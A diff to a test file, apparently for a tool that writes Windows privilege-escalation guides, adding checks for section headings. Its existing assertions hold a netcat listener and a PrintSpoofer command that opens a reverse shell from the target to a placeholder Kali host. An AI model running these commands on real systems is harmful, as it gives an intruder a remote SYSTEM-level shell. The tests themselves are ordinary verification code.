@@ -394,6 +394,19 @@ test("restricted service accounts recover their default token before impersonati
   assert.match(impersonate.working, /rlwrap nc -lvnp <SYSTEM_PORT>/);
   assert.match(impersonate.working, /"<PRINTSPOOFER_PATH>" -c "<NC_PATH> <KALI_IP> <SYSTEM_PORT> -e cmd\.exe"/);
   assert.match(impersonate.working, /Separate callback reports SYSTEM.*\*\*WIN-01\*\*/);
+  for (const heading of [
+    "Confirm the prerequisites",
+    "Fill the required values",
+    "Download PrintSpoofer on Kali",
+    "Transfer and verify PrintSpoofer",
+    "Use an interactive console",
+    "Prepare a clean reverse callback",
+    "Acquire and transfer Netcat if it is missing",
+    "Start and verify the SYSTEM callback",
+    "Interpret the result",
+  ]) {
+    assert.match(impersonate.working, new RegExp(`^### ${heading}$`, "m"));
+  }
 });
 
 test("the Windows privilege lane explains where evidence placeholders come from", async () => {
